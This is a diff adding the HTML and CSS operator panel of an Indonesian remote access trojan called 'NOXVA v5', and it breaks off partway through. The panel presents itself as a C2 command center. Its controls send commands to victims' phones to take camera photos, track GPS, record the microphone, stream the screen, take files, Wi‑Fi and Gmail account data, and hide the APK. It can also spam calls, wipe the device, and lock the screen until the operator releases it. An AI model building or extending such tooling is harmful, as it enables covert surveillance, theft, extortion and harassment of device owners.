@@ -1,0 +1,998 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>RAT CONTROL — NOXVA v5</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0f0f0f;--card:#1a1a1a;--glass:rgba(26,26,26,0.82);--blur:blur(12px);--ink:#f4f4f4;--muted:#888;--yellow:#fbd027;--red:#ef4444;--blue:#007bff;--green:#00a859;--topbar-h:64px}
+html,body{height:100%}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;background:var(--bg);color:var(--ink);overflow-x:hidden;overflow-y:auto;padding-bottom:84px}
+.bg-video{position:fixed;inset:0;z-index:-2;overflow:hidden}
+.bg-video video{width:100%;height:100%;object-fit:cover;opacity:0.15;filter:grayscale(0.5)}
+.bg-video::after{content:'';position:absolute;inset:0;background:radial-gradient(circle at 50% 0%,rgba(251,208,39,0.08),transparent 60%),rgba(15,15,15,0.88)}
+.topbar{position:sticky;top:0;z-index:50;height:var(--topbar-h);display:flex;align-items:center;gap:10px;padding:0 12px;background:var(--glass);backdrop-filter:var(--blur);-webkit-backdrop-filter:var(--blur);border-bottom:3px solid var(--yellow)}
+.menu-btn{width:42px;height:42px;flex-shrink:0;display:grid;place-items:center;background:var(--red);border:3px solid var(--yellow);box-shadow:3px 3px 0 #000;cursor:pointer}
+.menu-btn:active{transform:translate(3px,3px);box-shadow:0 0 0 #000}
+.menu-btn svg{width:20px;height:20px}
+.brand-badge{background:var(--yellow);color:#0f0f0f;font-weight:900;padding:6px 10px;font-size:13px;text-transform:uppercase;letter-spacing:1px;border:3px solid #000;box-shadow:3px 3px 0 #000}
+.ws-status{display:flex;align-items:center;gap:6px;padding:6px 10px;background:var(--card);border:2.5px solid var(--yellow);font-weight:900;font-size:10px;letter-spacing:1px;text-transform:uppercase;margin-left:auto;white-space:nowrap;color:var(--yellow)}
+.ws-dot{width:8px;height:8px;background:#666;border-radius:50%;flex-shrink:0}
+.ws-dot.online{background:var(--green);box-shadow:0 0 8px var(--green);animation:pulse 1.5s infinite}
+.ws-dot.offline{background:var(--red)}
+@keyframes pulse{50%{opacity:0.4}}
+.hero-banner{position:relative;width:100%;height:120px;border-bottom:3px solid var(--yellow);overflow:hidden;background:#000}
+.hero-banner video{width:100%;height:100%;object-fit:cover;opacity:0.35}
+.hero-text{position:absolute;inset:0;display:flex;flex-direction:column;justify-content:center;padding:0 20px;z-index:2}
+.hero-text h1{color:var(--yellow);font-size:clamp(18px,5vw,24px);text-transform:uppercase;line-height:1;text-shadow:3px 3px 0 #000;margin-bottom:6px;letter-spacing:-0.5px}
+.hero-text p{color:#fff;font-weight:700;font-size:10px;letter-spacing:2px;text-transform:uppercase;text-shadow:2px 2px 0 #000}
+.container{max-width:960px;margin:0 auto;padding:14px 12px 30px;display:flex;flex-direction:column;gap:12px}
+.stats-bar{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+.stat-pill{display:flex;flex-direction:column;align-items:center;justify-content:center;padding:10px 6px;background:var(--glass);backdrop-filter:var(--blur);-webkit-backdrop-filter:var(--blur);border:2.5px solid var(--yellow);box-shadow:3px 3px 0 #000;gap:2px}
+.stat-pill .lbl{font-size:9px;font-weight:900;letter-spacing:1px;text-transform:uppercase;color:var(--muted)}
+.stat-pill .val{font-size:20px;font-weight:900;color:var(--yellow)}
+.stat-pill .val.on{color:var(--green)}
+.stat-pill .val.sel{color:var(--blue)}
+.toolbar-row{display:flex;gap:8px}
+.search-box{flex:1;display:flex;align-items:center;gap:8px;background:var(--card);border:2.5px solid var(--yellow);box-shadow:3px 3px 0 #000;padding:0 12px;height:46px}
+.search-box svg{width:16px;height:16px;flex-shrink:0;color:var(--yellow)}
+.search-box input{flex:1;border:none;outline:none;background:transparent;font-family:inherit;font-weight:700;font-size:13px;min-width:0;color:var(--ink)}
+.search-box input::placeholder{text-transform:uppercase;letter-spacing:1px;font-size:11px;color:var(--muted)}
+.refresh-btn{width:46px;height:46px;flex-shrink:0;display:grid;place-items:center;background:var(--blue);color:#fff;border:2.5px solid var(--yellow);box-shadow:3px 3px 0 #000;cursor:pointer}
+.refresh-btn:active{transform:translate(2px,2px);box-shadow:0 0 0 #000}
+.refresh-btn svg{width:18px;height:18px}
+.batch-bar{display:none;align-items:center;gap:6px;background:var(--yellow);color:#0f0f0f;border:3px solid #000;box-shadow:3px 3px 0 #000;padding:8px 10px;flex-wrap:wrap}
+.batch-bar.show{display:flex}
+.batch-bar .batch-text{flex:1;font-size:11px;font-weight:900;letter-spacing:0.5px;min-width:100px}
+.batch-btn{padding:6px 10px;background:#0f0f0f;color:var(--yellow);border:2px solid #0f0f0f;font-family:inherit;font-weight:900;font-size:10px;letter-spacing:1px;text-transform:uppercase;cursor:pointer}
+.batch-btn.danger{background:var(--red);color:#fff}
+.batch-btn.close{background:#fff;color:#0f0f0f}
+.device-list{display:flex;flex-direction:column;gap:8px;max-height:40vh;overflow-y:auto;padding:2px}
+.device-list::-webkit-scrollbar{width:6px}
+.device-list::-webkit-scrollbar-thumb{background:var(--yellow);border-radius:3px}
+.device-card{display:flex;align-items:center;gap:10px;background:var(--glass);backdrop-filter:var(--blur);-webkit-backdrop-filter:var(--blur);border:2.5px solid #333;box-shadow:3px 3px 0 #000;padding:10px 12px;cursor:pointer;transition:0.12s}
+.device-card:hover{border-color:var(--yellow)}
+.device-card.selected{border-color:var(--blue);background:rgba(0,123,255,0.12)}
+.device-card.active-detail{border-color:var(--green);background:rgba(0,168,89,0.12)}
+.device-check{width:22px;height:22px;flex-shrink:0;border:2.5px solid var(--yellow);background:#0f0f0f;display:grid;place-items:center;cursor:pointer}
+.device-check.on{background:var(--blue)}
+.device-check svg{width:14px;height:14px;color:#fff}
+.device-avatar{width:36px;height:36px;flex-shrink:0;background:var(--yellow);color:#0f0f0f;border:2px solid #000;display:grid;place-items:center;font-weight:900;font-size:14px}
+.device-info{flex:1;min-width:0}
+.device-model{font-size:12px;font-weight:900;color:var(--ink);text-transform:uppercase;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.device-id{font-size:10px;font-weight:700;color:var(--muted);font-family:monospace;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.device-status{width:10px;height:10px;border-radius:50%;flex-shrink:0;background:var(--green);box-shadow:0 0 6px var(--green)}
+.empty-state{text-align:center;padding:40px 20px;font-weight:900;text-transform:uppercase;letter-spacing:1px;font-size:11px;color:var(--muted);border:2.5px dashed var(--yellow);background:rgba(251,208,39,0.04);line-height:1.6}
+.detail-panel{display:none;flex-direction:column;gap:10px;margin-top:6px}
+.detail-panel.show{display:flex}
+.panel-title{font-size:14px;font-weight:900;text-transform:uppercase;letter-spacing:-0.3px;display:flex;align-items:center;justify-content:space-between;padding:10px 12px;background:var(--yellow);color:#0f0f0f;border:3px solid #000;box-shadow:3px 3px 0 #000;gap:8px}
+.panel-title span{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.panel-title small{font-size:9px;opacity:0.75;letter-spacing:1px;font-family:monospace}
+.tabs{display:flex;gap:6px;overflow-x:auto;padding-bottom:2px;scrollbar-width:none}
+.tabs::-webkit-scrollbar{display:none}
+.tab-btn{flex-shrink:0;padding:9px 12px;background:var(--card);border:2.5px solid #333;color:var(--muted);font-family:inherit;font-weight:900;font-size:10px;text-transform:uppercase;letter-spacing:0.8px;cursor:pointer;transition:0.1s}
+.tab-btn.active{background:var(--yellow);color:#0f0f0f;border-color:#000}
+.tab-btn:active{transform:translate(1px,1px)}
+.panel{display:none;background:var(--glass);backdrop-filter:var(--blur);-webkit-backdrop-filter:var(--blur);border:2.5px solid var(--yellow);box-shadow:3px 3px 0 #000;padding:14px}
+.panel.active{display:block}
+.info-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.info-box{background:rgba(0,0,0,0.4);padding:10px;border:2px solid #333}
+.info-lbl{font-size:9px;font-weight:900;letter-spacing:1px;text-transform:uppercase;color:var(--muted);margin-bottom:3px}
+.info-val{font-size:12px;font-weight:900;color:var(--yellow);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.cmd-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:12px}
+.cmd-btn{padding:12px 8px;background:#0f0f0f;border:2.5px solid var(--yellow);box-shadow:2px 2px 0 #000;font-family:inherit;font-weight:900;font-size:10px;text-transform:uppercase;letter-spacing:0.5px;cursor:pointer;display:flex;flex-direction:column;align-items:center;gap:6px;color:var(--ink);transition:0.1s}
+.cmd-btn:active{transform:translate(2px,2px);box-shadow:0 0 0 #000}
+.cmd-btn svg{width:18px;height:18px;stroke:currentColor;fill:none;stroke-width:2.5}
+.cmd-btn.danger{background:var(--red);color:#fff;border-color:#000}
+.cmd-btn.warn{background:var(--yellow);color:#0f0f0f;border-color:#000}
+.cmd-btn.good{background:var(--green);color:#fff;border-color:#000}
+.cmd-btn.blue{background:var(--blue);color:#fff;border-color:#000}
+.field{margin-bottom:10px}
+.field-lbl{font-size:10px;font-weight:900;letter-spacing:1px;text-transform:uppercase;color:var(--yellow);margin-bottom:5px;display:block}
+.field-input,.field-textarea{width:100%;padding:10px;background:#0a0a0a;border:2.5px solid #333;color:var(--ink);font-family:inherit;font-weight:700;font-size:13px;outline:none;transition:0.15s}
+.field-input:focus,.field-textarea:focus{border-color:var(--yellow);box-shadow:0 0 0 3px rgba(251,208,39,0.15)}
+.row-2{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.file-list{display:flex;flex-direction:column;gap:6px;max-height:360px;overflow-y:auto}
+.file-item{display:flex;align-items:center;gap:10px;padding:10px;background:#0a0a0a;border:2px solid #333}
+.file-icon{width:32px;height:32px;flex-shrink:0;display:grid;place-items:center;background:var(--yellow);color:#0f0f0f;font-weight:900;font-size:10px;border:2px solid #000}
+.file-info{flex:1;min-width:0}
+.file-name{font-size:12px;font-weight:900;color:var(--ink);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.file-meta{font-size:10px;font-weight:700;color:var(--muted);font-family:monospace;margin-top:2px}
+.file-dl{padding:6px 10px;background:var(--blue);color:#fff;border:2px solid #000;font-family:inherit;font-weight:900;font-size:9px;letter-spacing:1px;text-transform:uppercase;cursor:pointer;flex-shrink:0}
+.file-dl:active{transform:translate(1px,1px)}
+.gallery-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:6px}
+.gallery-item{position:relative;aspect-ratio:1;background:#0a0a0a;border:2px solid #333;overflow:hidden;cursor:pointer}
+.gallery-item img{width:100%;height:100%;object-fit:cover;display:block}
+.gallery-item:active{transform:scale(0.97)}
+.gallery-item .g-time{position:absolute;bottom:0;left:0;right:0;background:rgba(0,0,0,0.75);color:var(--yellow);font-size:8px;font-weight:900;padding:2px 4px;text-align:center;font-family:monospace}
+.screen-wrap{background:#000;border:2.5px solid var(--yellow);aspect-ratio:9/16;max-height:65vh;margin:0 auto 12px;display:flex;align-items:center;justify-content:center;overflow:hidden;position:relative}
+.screen-wrap img{width:100%;height:100%;object-fit:contain;display:none}
+.screen-empty{color:var(--muted);font-size:11px;font-weight:900;letter-spacing:2px;text-transform:uppercase;text-align:center;padding:20px}
+.console{background:#000;border:2.5px solid #333;height:180px;overflow-y:auto;padding:10px;font-family:'Courier New',monospace;font-size:11px;color:#d0d0d0;margin-top:10px}
+.console::-webkit-scrollbar{width:6px}
+.console::-webkit-scrollbar-thumb{background:var(--yellow)}
+.cline{margin-bottom:3px;word-break:break-word}
+.cline.ok{color:var(--green)}
+.cline.err{color:var(--red)}
+.cline.info{color:var(--yellow)}
+.cline.dim{color:var(--muted)}
+.danger-box{padding:14px;background:rgba(239,68,68,0.08);border:2.5px dashed var(--red);margin-bottom:10px}
+.danger-box h4{font-size:11px;font-weight:900;text-transform:uppercase;color:var(--red);margin-bottom:8px;letter-spacing:1px}
+.danger-box p{font-size:11px;color:var(--muted);line-height:1.5;margin-bottom:10px}
+/* CHAT */
+.chat-wrap{display:flex;flex-direction:column;gap:8px;height:52vh;min-height:320px}
+.chat-messages{flex:1;overflow-y:auto;background:#000;border:2.5px solid #333;padding:10px;display:flex;flex-direction:column;gap:6px}
+.chat-messages::-webkit-scrollbar{width:6px}
+.chat-messages::-webkit-scrollbar-thumb{background:var(--yellow)}
+.chat-msg{max-width:82%;padding:8px 12px;font-size:12px;border:2px solid #000;word-break:break-word;line-height:1.4}
+.chat-msg.them{align-self:flex-start;background:var(--red);color:#fff}
+.chat-msg.you{align-self:flex-end;background:var(--blue);color:#fff}
+.chat-msg .time{font-size:8px;opacity:0.7;display:block;margin-top:3px;font-family:'Courier New',monospace}
+.chat-input-row{display:flex;gap:6px}
+.chat-empty{text-align:center;color:var(--muted);font-size:11px;padding:20px;font-weight:900;letter-spacing:1px}
+.scrim{position:fixed;inset:0;background:rgba(0,0,0,0.7);z-index:90;opacity:0;pointer-events:none;transition:opacity 0.2s}
+.scrim.open{opacity:1;pointer-events:auto}
+.drawer{position:fixed;top:0;left:0;height:100%;width:280px;background:var(--bg);border-right:3px solid var(--yellow);z-index:100;transform:translateX(-100%);transition:transform 0.25s;display:flex;flex-direction:column}
+.drawer.open{transform:translateX(0)}
+.drawer-head{display:flex;align-items:center;justify-content:space-between;padding:16px;border-bottom:3px solid var(--yellow);background:var(--card)}
+.drawer-head h2{font-size:16px;text-transform:uppercase;color:var(--yellow);letter-spacing:2px}
+.drawer-close{width:36px;height:36px;display:grid;place-items:center;background:var(--red);color:#fff;border:2.5px solid var(--yellow);cursor:pointer}
+.drawer-nav{flex:1;overflow-y:auto;padding:12px;display:flex;flex-direction:column;gap:8px}
+.nav-item-link{display:flex;align-items:center;gap:12px;padding:12px 14px;text-decoration:none;color:var(--ink);font-weight:900;text-transform:uppercase;font-size:12px;border:2.5px solid #333;background:var(--card);letter-spacing:0.5px;cursor:pointer}
+.nav-item-link:active{transform:translate(2px,2px)}
+.nav-item-link.active{background:var(--yellow);color:#0f0f0f;border-color:#000}
+.drawer-foot{padding:14px;border-top:3px solid var(--yellow);font-size:10px;font-weight:900;text-transform:uppercase;color:var(--muted);letter-spacing:1px}
+.toast{position:fixed;bottom:90px;left:50%;transform:translateX(-50%) translateY(20px);background:var(--yellow);color:#0f0f0f;font-weight:900;font-size:12px;padding:10px 18px;border:3px solid #000;box-shadow:3px 3px 0 #000;z-index:300;opacity:0;pointer-events:none;transition:all 0.2s;text-align:center;max-width:90vw}
+.toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+.modal{position:fixed;inset:0;background:rgba(0,0,0,0.85);z-index:250;display:none;align-items:center;justify-content:center;padding:20px;overflow-y:auto}
+.modal.show{display:flex}
+.modal-box{background:var(--card);border:3px solid var(--yellow);box-shadow:4px 4px 0 #000;padding:20px;max-width:420px;width:100%}
+.modal-box h3{font-size:14px;font-weight:900;text-transform:uppercase;color:var(--yellow);margin-bottom:12px;letter-spacing:1px}
+.modal-box p{font-size:12px;color:var(--ink);line-height:1.5;margin-bottom:14px}
+.modal-actions{display:flex;gap:8px}
+.modal-actions .cmd-btn{flex:1}
+.lightbox{position:fixed;inset:0;background:rgba(0,0,0,0.95);z-index:260;display:none;align-items:center;justify-content:center;padding:20px}
+.lightbox.show{display:flex}
+.lightbox img{max-width:100%;max-height:90vh;object-fit:contain;border:3px solid var(--yellow)}
+.lightbox-close{position:absolute;top:20px;right:20px;width:44px;height:44px;background:var(--red);color:#fff;border:3px solid var(--yellow);display:grid;place-items:center;cursor:pointer;font-size:20px;font-weight:900}
+.uuid-tip{padding:10px 12px;background:rgba(251,208,39,0.08);border:2px dashed var(--yellow);font-size:11px;line-height:1.5;color:var(--ink);margin-bottom:12px}
+.uuid-tip code{background:#000;padding:1px 6px;color:var(--yellow);font-family:'Courier New',monospace;font-size:10px;border:1px solid #333}
+.uuid-form{display:flex;gap:8px;margin-bottom:10px}
+.uuid-input{flex:1;padding:10px 12px;background:#0a0a0a;border:2.5px solid #333;color:var(--ink);font-family:inherit;font-weight:700;font-size:13px;outline:none;transition:0.15s;min-width:0}
+.uuid-input:focus{border-color:var(--yellow);box-shadow:0 0 0 3px rgba(251,208,39,0.15)}
+.uuid-gen-btn{padding:10px 16px;background:var(--green);color:#fff;border:2.5px solid #000;box-shadow:3px 3px 0 #000;font-family:inherit;font-weight:900;font-size:11px;text-transform:uppercase;letter-spacing:1px;cursor:pointer;flex-shrink:0;white-space:nowrap}
+.uuid-gen-btn:active{transform:translate(2px,2px);box-shadow:0 0 0 #000}
+.uuid-list{display:flex;flex-direction:column;gap:8px;max-height:340px;overflow-y:auto;padding-right:2px}
+.uuid-list::-webkit-scrollbar{width:6px}
+.uuid-list::-webkit-scrollbar-thumb{background:var(--yellow)}
+.uuid-card{background:#0a0a0a;border:2px solid #333;padding:10px 12px;display:flex;align-items:center;gap:10px;border-left:3px solid var(--yellow)}
+.uuid-info{flex:1;min-width:0}
+.uuid-label{font-size:12px;font-weight:900;color:var(--yellow);text-transform:uppercase;letter-spacing:0.5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.uuid-value{font-size:10px;font-family:'Courier New',monospace;color:var(--ink);word-break:break-all;margin-top:3px;line-height:1.4}
+.uuid-time{font-size:9px;color:var(--muted);font-family:'Courier New',monospace;margin-top:2px}
+.uuid-actions{display:flex;flex-direction:column;gap:4px;flex-shrink:0}
+.uuid-btn{padding:6px 10px;background:var(--blue);color:#fff;border:2px solid #000;font-family:inherit;font-weight:900;font-size:9px;letter-spacing:1px;text-transform:uppercase;cursor:pointer;white-space:nowrap}
+.uuid-btn.danger{background:var(--red)}
+.uuid-btn:active{transform:translate(1px,1px)}
+.bottom-nav{position:fixed;bottom:0;left:0;right:0;height:70px;background:#0a0a0a;border-top:3px solid var(--yellow);display:flex;align-items:center;justify-content:space-between;z-index:30;padding-bottom:env(safe-area-inset-bottom);padding-left:10px;padding-right:10px}
+.nav-item{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:4px;color:#666;font-size:10px;font-weight:700;text-decoration:none;height:100%;transition:color 0.15s}
+.nav-icon-wrap{width:24px;height:24px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+.nav-icon{width:24px;height:24px;stroke:currentColor;fill:none;stroke-width:2.5}
+.nav-item.active{color:var(--yellow)}
+.nav-item.active .nav-icon-wrap{background:var(--yellow);border:2px solid #000;border-radius:50%;width:48px;height:48px;margin-top:-24px;box-shadow:0 -2px 0 #000}
+.nav-item.active .nav-icon{stroke:#0f0f0f}
+.nav-center-wrap{position:relative;flex:0 0 70px;height:100%;display:flex;justify-content:center}
+.nav-center-btn{position:absolute;top:-26px;width:56px;height:56px;background:var(--yellow);border:3px solid #000;border-radius:50%;display:grid;place-items:center;box-shadow:0 4px 0 #000;text-decoration:none;color:#0f0f0f}
+.nav-center-btn svg{width:26px;height:26px;stroke:currentColor;fill:none;stroke-width:2.5}
+.nav-center-btn.active{background:var(--red);color:#fff}
+</style>
+<style id="noxva-navigation-cleanup">/* NOXVA V5: navigasi global dinonaktifkan pada halaman non-menu utama */
+nav,.bottom-nav,.drawer-nav,.menu-btn,.sidebar,.sidebar-overlay,.sidebar-backdrop,.drawer-overlay,.mobile-nav,.top-nav,.navbar,.navigation-bar,.nav-center-wrap{display:none!important;}
+</style>
+</head>
+<body>
+<div class="bg-video"><video autoplay muted loop playsinline><source src="nael.mp4" type="video/mp4"></video></div>
+
+<header class="topbar">
+  <button class="menu-btn" id="menuBtn"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3"><line x1="3" y1="6" x2="21" y2="6"/><line x1="3" y1="12" x2="21" y2="12"/><line x1="3" y1="18" x2="21" y2="18"/></svg></button>
+  <div class="brand-badge">RAT v5</div>
+  <div class="ws-status"><span class="ws-dot offline" id="wsDot"></span><span id="wsLabel">OFFLINE</span></div>
+</header>
+
+<div class="hero-banner">
+  <video autoplay muted loop playsinline><source src="123.mp4" type="video/mp4"></video>
+  <div class="hero-text"><h1>C2 COMMAND CENTER</h1><p id="heroInfo">Real-time device control</p></div>
+</div>
+
+<div class="container">
+  <div class="stats-bar">
+    <div class="stat-pill"><span class="lbl">TOTAL</span><span class="val" id="statTotal">0</span></div>
+    <div class="stat-pill"><span class="lbl">ONLINE</span><span class="val on" id="statOnline">0</span></div>
+    <div class="stat-pill"><span class="lbl">SELECTED</span><span class="val sel" id="statSelected">0</span></div>
+  </div>
+
+  <div class="toolbar-row">
+    <div class="search-box">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><circle cx="11" cy="11" r="7"/><line x1="21" y1="21" x2="16.5" y2="16.5"/></svg>
+      <input type="text" id="searchInput" placeholder="Cari device id / model..." autocomplete="off">
+    </div>
+    <button class="refresh-btn" id="refreshBtn" title="Sync"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="23 4 23 10 17 10"/><path d="M20.49 15a9 9 0 1 1-2.12-9.36L23 10"/></svg></button>
+  </div>
+
+  <div class="batch-bar" id="batchBar">
+    <div class="batch-text"><b id="batchCount">0</b> device dipilih</div>
+    <button class="batch-btn" onclick="batchBroadcast('camera_front')">CAM</button>
+    <button class="batch-btn" onclick="batchBroadcast('location')">GPS</button>
+    <button class="batch-btn" onclick="batchBroadcast('unlock')">UNLOCK</button>
+    <button class="batch-btn danger" onclick="batchBroadcast('wipe')">WIPE</button>
+    <button class="batch-btn close" onclick="clearSelection()">X</button>
+  </div>
+
+  <div class="device-list" id="deviceList">
+    <div class="empty-state">Menunggu device online...<br><small style="opacity:0.6;font-size:10px;">Install APK atau buka web RAT</small></div>
+  </div>
+
+  <div class="detail-panel" id="detailPanel">
+    <div class="panel-title"><span id="detailModel">-</span><small id="detailId">ID: -</small></div>
+
+    <div class="tabs">
+      <button class="tab-btn active" data-tab="p-dash">DASH</button>
+      <button class="tab-btn" data-tab="p-cmd">CMD</button>
+      <button class="tab-btn" data-tab="p-chat">CHAT</button>
+      <button class="tab-btn" data-tab="p-files">FILES</button>
+      <button class="tab-btn" data-tab="p-gallery">GALLERY</button>
+      <button class="tab-btn" data-tab="p-screen">SCREEN</button>
+      <button class="tab-btn" data-tab="p-spam">SPAM</button>
+      <button class="tab-btn" data-tab="p-info">INFO</button>
+      <button class="tab-btn" data-tab="p-danger">DANGER</button>
+    </div>
+
+    <div class="panel active" id="p-dash">
+      <div class="info-grid">
+        <div class="info-box"><div class="info-lbl">Model</div><div class="info-val" id="infoModel">-</div></div>
+        <div class="info-box"><div class="info-lbl">OS</div><div class="info-val" id="infoOs">-</div></div>
+        <div class="info-box"><div class="info-lbl">Source</div><div class="info-val" id="infoSource">-</div></div>
+        <div class="info-box"><div class="info-lbl">Status</div><div class="info-val" id="infoStatus" style="color:var(--green)">ONLINE</div></div>
+      </div>
+      <div class="console" id="consoleBox">
+        <div class="cline info">NOXVA C2 v5 terminal</div>
+        <div class="cline dim">Awaiting events...</div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-cmd">
+      <div class="cmd-grid">
+        <button class="cmd-btn" onclick="sendCmd('camera_front')"><svg viewBox="0 0 24 24"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/></svg>CAM FRONT</button>
+        <button class="cmd-btn" onclick="sendCmd('camera_back')"><svg viewBox="0 0 24 24"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/><circle cx="12" cy="13" r="1.5" fill="currentColor"/></svg>CAM BACK</button>
+        <button class="cmd-btn" onclick="sendCmd('location')"><svg viewBox="0 0 24 24"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>GPS</button>
+        <button class="cmd-btn" onclick="sendCmd('mic')"><svg viewBox="0 0 24 24"><rect x="9" y="2" width="6" height="12" rx="3"/><path d="M5 10v2a7 7 0 0 0 14 0v-2"/><line x1="12" y1="19" x2="12" y2="22"/></svg>MIC</button>
+        <button class="cmd-btn warn" onclick="sendCmd('reload')">RELOAD</button>
+        <button class="cmd-btn warn" onclick="sendAlert()">ALERT</button>
+        <button class="cmd-btn warn" onclick="sendRedirect()">REDIRECT</button>
+        <button class="cmd-btn danger" onclick="sendCmd('wipe')">WIPE</button>
+      </div>
+
+      <div class="field-lbl" style="margin-top:10px;">APK CONTROL</div>
+      <div class="cmd-grid">
+        <button class="cmd-btn warn" onclick="sendCmd('hide_apk')">HIDE APK</button>
+        <button class="cmd-btn warn" onclick="sendCmd('screen_lines')">SCREEN LINES</button>
+        <button class="cmd-btn warn" onclick="sendCmd('play_video',{src:'lock_idiot.mp4'})">VIDEO IDIOT</button>
+        <button class="cmd-btn warn" onclick="sendCmd('play_video',{src:'seram.mp4'})">VIDEO SERAM</button>
+      </div>
+    </div>
+
+    <div class="panel" id="p-chat">
+      <div class="chat-wrap">
+        <div class="chat-messages" id="chatMessages">
+          <div class="chat-empty">Belum ada chat.<br><small style="font-size:9px;">Target harus buka lock_chat.html</small></div>
+        </div>
+        <div class="chat-input-row">
+          <input type="text" id="chatInput" class="field-input" placeholder="Ketik pesan untuk target..." maxlength="500" autocomplete="off">
+          <button class="cmd-btn blue" onclick="sendChat()" style="padding:10px 16px;flex-direction:row;gap:4px;flex-shrink:0;">SEND</button>
+        </div>
+        <div class="row-2" style="margin-top:8px;">
+          <button class="cmd-btn danger" onclick="sendCmd('unlock')">UNLOCK TARGET</button>
+          <button class="cmd-btn" onclick="loadChat()">REFRESH</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-files">
+      <div class="row-2" style="margin-bottom:10px;">
+        <button class="cmd-btn blue" onclick="scanFiles()">SCAN FILES</button>
+        <button class="cmd-btn" onclick="loadFiles()">REFRESH</button>
+      </div>
+      <div class="field-lbl">Path target</div>
+      <input class="field-input" id="filePathInput" placeholder="/sdcard/DCIM" style="margin-bottom:10px;">
+      <div class="file-list" id="fileList">
+        <div class="empty-state">Belum ada file. Tekan SCAN FILES.</div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-gallery">
+      <div class="row-2" style="margin-bottom:10px;">
+        <button class="cmd-btn good" onclick="snapGallery()">AMBIL FOTO</button>
+        <button class="cmd-btn" onclick="loadGallery()">REFRESH</button>
+      </div>
+      <div class="gallery-grid" id="galleryGrid">
+        <div class="empty-state" style="grid-column:1/-1;">Belum ada capture.</div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-screen">
+      <div class="row-2" style="margin-bottom:10px;">
+        <button class="cmd-btn good" onclick="startScreen()">START</button>
+        <button class="cmd-btn danger" onclick="stopScreen()">STOP</button>
+      </div>
+      <div class="screen-wrap">
+        <img id="screenImg" alt="">
+        <div class="screen-empty" id="screenEmpty">NO STREAM<br><small style="font-size:9px;opacity:0.6;">Tekan START untuk memulai live screen</small></div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-spam">
+      <div class="field-lbl">SPAM CALL</div>
+      <div class="row-2" style="margin-bottom:8px;">
+        <input class="field-input" id="spamCallNumber" placeholder="628xxx" inputmode="numeric">
+        <input class="field-input" id="spamCallCount" placeholder="Count" type="number" value="5" min="1" max="50">
+      </div>
+      <div class="row-2" style="margin-bottom:12px;">
+        <button class="cmd-btn danger" onclick="spamCall()">START CALL</button>
+        <button class="cmd-btn" onclick="sendCmd('spam_call_stop')">STOP</button>
+      </div>
+
+      <div class="field-lbl">SPAM FLASH</div>
+      <div class="row-2" style="margin-bottom:12px;">
+        <button class="cmd-btn warn" onclick="sendCmd('flash_spam',{duration:30})">FLASH SPAM 30s</button>
+        <button class="cmd-btn" onclick="sendCmd('flash_spam_stop')">STOP</button>
+      </div>
+
+      <div class="field-lbl">MANUAL FLASH</div>
+      <div class="row-2">
+        <button class="cmd-btn good" onclick="sendCmd('flash_on')">FLASH ON</button>
+        <button class="cmd-btn" onclick="sendCmd('flash_off')">FLASH OFF</button>
+      </div>
+    </div>
+
+    <div class="panel" id="p-info">
+      <div class="field-lbl">WIFI NETWORKS</div>
+      <button class="cmd-btn blue" onclick="refreshWifi()" style="margin-bottom:10px;width:100%;">REFRESH WIFI</button>
+      <div class="file-list" id="wifiList" style="margin-bottom:14px;">
+        <div class="empty-state" style="padding:20px;">Belum diambil.</div>
+      </div>
+
+      <div class="field-lbl">GMAIL ACCOUNTS</div>
+      <button class="cmd-btn blue" onclick="refreshGmail()" style="margin-bottom:10px;width:100%;">REFRESH GMAIL</button>
+      <div class="file-list" id="gmailList">
+        <div class="empty-state" style="padding:20px;">Belum diambil.</div>
+      </div>
+    </div>
+
+    <div class="panel" id="p-danger">
+      <div class="danger-box">
+        <h4>LOCK SCREEN (NO PASSWORD)</h4>
+        <p>Kunci layar target dengan efek flash+noise menakutkan. Tanpa password, hanya admin yang bisa unlock.</p>
+        <button class="cmd-btn danger" onclick="lockScreenOnly()" style="width:100%;">LOCK SCREEN</button>
+      </div>
+
+      <div class="danger-box">
+        <h4>LOCK PASSWORD</h4>
+        <p>Kunci layar target dengan password. Target harus tahu password untuk unlock, atau admin unlock paksa.</p>
+        <div class="row-2" style="margin-bottom:8px;">
+          <input class="field-input" id="lockPassInput" placeholder="Sandi unlock" maxlength="16">
+          <button class="cmd-btn danger" onclick="lockPassword()">LOCK</button>
+        </div>
+      </div>
+
+      <div class="danger-box">
+        <h4>LOCK CHAT</h4>
+        <p>Kunci target dengan overlay chat real-time. Target tidak bisa keluar sampai admin UNLOCK.</p>
